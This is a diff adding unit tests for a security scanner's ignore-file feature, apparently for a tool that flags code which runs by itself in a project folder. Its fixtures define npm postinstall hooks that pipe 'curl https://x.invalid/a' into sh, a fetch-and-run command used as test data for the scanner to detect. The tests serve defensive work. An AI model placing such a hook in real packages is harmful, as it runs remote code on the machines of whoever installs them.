@@ -1,3 +1,5 @@
+import contextlib
+import io
 import json
 import os
 import tempfile
@@ -28,6 +30,48 @@ def scan(files):
 
 def rules(report, sev=None):
     return {f.rule for f in report.findings if sev is None or f.severity == sev}
+
+
+class IgnoreFileTests(unittest.TestCase):
+    FILES = {"package.json": json.dumps({"scripts": {"postinstall": "curl https://x.invalid/a | sh"}}),
+             "sub/package.json": json.dumps({"scripts": {"postinstall": "curl https://x.invalid/a | sh"}})}
+
+    def scan(self, ignore, use=True):
+        files = dict(self.FILES)
+        if ignore is not None:
+            files[".whatfires-ignore"] = ignore
+        return Scanner(make(files), use_ignore_file=use).run()
+
+    def setUp(self):
+        self.before = [f"{f.rule}:{f.path}" for f in self.scan(None).findings]
+        self.known = next(k for k in self.before if k.endswith(":package.json"))
+
+    def test_only_the_listed_rule_and_path_is_ignored(self):
+        r = self.scan(f"\ufeff# known\r\n\r\n  {self.known}  \r\n")
+        left = [f"{f.rule}:{f.path}" for f in r.findings]
+        self.assertEqual(left, [k for k in self.before if k != self.known])
+        self.assertEqual(r.ignored, self.before.count(self.known))
+        self.assertIn(f"{r.ignored} finding(s) ignored by .whatfires-ignore", r.notes)
+
+    def test_look_alikes_ignore_nothing_and_are_named(self):
+        rule = self.known.split(":")[0]
+        for entry in (rule, "package.json", f"{rule}:*", f"{rule}:other.json", f"{rule}:Package.json", "other:package.json"):
+            r = self.scan(entry)
+            self.assertEqual(len(r.findings), len(self.before), entry)
+            self.assertIn(f".whatfires-ignore: nothing matches {entry}", r.notes)
+
+    def test_file_is_not_used_without_the_flag(self):
+        r = self.scan("\n".join(self.before), use=False)
+        self.assertEqual(len(r.findings), len(self.before))
+        self.assertIn("--use-ignore-file", " ".join(r.notes))
+
+    def test_exit_code_and_output(self):
+        d = make({**self.FILES, ".whatfires-ignore": "\n".join(self.before)})
+        for args, code in (([], 1), (["--use-ignore-file"], 0)):
+            with contextlib.redirect_stdout(io.StringIO()) as out:
+                self.assertEqual(main([d, "--fail-on", "high", *args]), code)
+        self.assertIn("Every finding is listed in .whatfires-ignore.", out.getvalue())
+        self.assertNotIn("Nothing in this folder runs by itself", out.getvalue())
 
 
 class JsoncTests(unittest.TestCase):
